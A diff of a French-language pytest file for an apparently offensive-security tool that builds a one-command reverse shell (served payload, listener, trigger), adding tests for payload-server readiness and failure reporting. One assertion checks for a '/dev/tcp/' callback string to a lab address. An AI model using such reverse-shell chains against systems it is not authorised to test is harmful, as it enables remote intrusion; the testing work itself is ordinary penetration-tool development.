@@ -1,9 +1,13 @@
 """Reverse shell en une commande : payload servi + listener + trigger (point 13 DarkTrust)."""
 
+import socket
+import threading
+import time
+
 import pytest
 from fastapi.testclient import TestClient
 
-from chocoscan import revshells
+from chocoscan import revshells, shells
 from chocoscan.server import create_app
 
 TOKEN = "test-token"
@@ -70,6 +74,14 @@ def test_staging_refuse_port_http_egal_au_listener():
 
 # ── endpoint : monte la chaîne ────────────────────────────────────────────────
 
+def _nothing_listens(monkeypatch):
+    """Les jobs sont faux : les ports paraissent libres, et le serveur du payload prêt."""
+    async def ready(*a, **k):
+        return True
+    monkeypatch.setattr("chocoscan.shells.port_is_free", lambda *a, **k: True)
+    monkeypatch.setattr("chocoscan.shells.wait_listening", ready)
+
+
 def test_revshell_monte_la_chaine(client, monkeypatch):
     _make_ws(client)
     started = []
@@ -82,7 +94,7 @@ def test_revshell_monte_la_chaine(client, monkeypatch):
         self.jobs[job.id] = job
         return job
     monkeypatch.setattr("chocoscan.jobs.JobManager.start", fake_start)
-    monkeypatch.setattr("chocoscan.shells.port_is_free", lambda *a, **k: True)
+    _nothing_listens(monkeypatch)
 
     r = client.post("/api/workspaces/box/revshell", headers=H,
                     json={"lhost": "10.10.14.2", "lport": 4444, "os": "linux"})
@@ -99,7 +111,7 @@ def test_revshell_monte_la_chaine(client, monkeypatch):
     assert payload.is_file() and "/dev/tcp/10.10.14.2/4444" in payload.read_text()
 
 
-def _fake_jobs(monkeypatch):
+def _fake_jobs(monkeypatch, on_start=None):
     started = []
 
     async def fake_start(self, ws, tool, argv, out_base, **kwargs):
@@ -109,9 +121,12 @@ def _fake_jobs(monkeypatch):
         self.jobs[job.id] = job
         self._save_meta(ws, job)               # list_jobs part des .job.json
         started.append(job)
+        if on_start:
+            on_start(job)
         return job
     monkeypatch.setattr("chocoscan.jobs.JobManager.start", fake_start)
-    monkeypatch.setattr("chocoscan.shells.port_is_free", lambda *a, **k: True)
+    if on_start is None:
+        _nothing_listens(monkeypatch)
     return started
 
 
@@ -128,6 +143,56 @@ def test_deuxieme_clic_reutilise_serveur_et_listener_en_attente(client, monkeypa
     assert first["reused"] == [] and again["reused"] == ["serveur", "listener"]
     assert (again["serve_job"], again["listener_job"]) == (first["serve_job"], first["listener_job"])
     assert again["url"] == first["url"] and len(started) == 2
+
+
+def _free_port():
+    with socket.socket() as s:
+        s.bind(("127.0.0.1", 0))
+        return s.getsockname()[1]
+
+
+def test_commande_donnee_quand_le_payload_est_vraiment_servi(client, monkeypatch):
+    """Sur une machine chargée, le serveur met un instant à écouter : une commande lancée
+    avant ne trouverait personne, et le shell n'arriverait jamais."""
+    _make_ws(client)
+    stop = threading.Event()
+
+    def serve_late(job):
+        def run():
+            time.sleep(0.4)
+            with socket.create_server(("127.0.0.1", int(job.argv[3]))):
+                stop.wait(10)
+        if job.tool == "serve-peas":
+            threading.Thread(target=run, daemon=True).start()
+    _fake_jobs(monkeypatch, serve_late)
+    try:
+        data = _revshell(client, lport=_free_port()).json()
+        socket.create_connection(("127.0.0.1", data["http_port"]), timeout=3).close()
+    finally:
+        stop.set()
+    assert data["serve_job"] and data["notes"] == []
+
+
+def test_serveur_du_payload_arrete_n_est_pas_annonce(client, monkeypatch):
+    _make_ws(client)
+
+    def crash(job):
+        if job.tool == "serve-peas":
+            job.status = "failed"
+    _fake_jobs(monkeypatch, crash)
+    before = time.monotonic()
+    data = _revshell(client, lport=_free_port()).json()
+    assert data["serve_job"] is None and data["listener_job"]
+    assert "arrêté" in data["notes"][0]
+    assert time.monotonic() - before < 3          # rien à attendre d'un serveur mort
+
+
+def test_serveur_du_payload_trop_lent_est_signale(client, monkeypatch):
+    _make_ws(client)
+    _fake_jobs(monkeypatch, lambda job: None)     # lancé, mais n'écoute jamais
+    monkeypatch.setattr(shells, "SERVER_WAIT", 0.2)
+    data = _revshell(client, lport=_free_port()).json()
+    assert data["serve_job"] and "attends" in data["notes"][0]
 
 
 def test_autre_port_nouveau_listener_et_shell_deja_recu_propose_un_port_libre(client, monkeypatch):
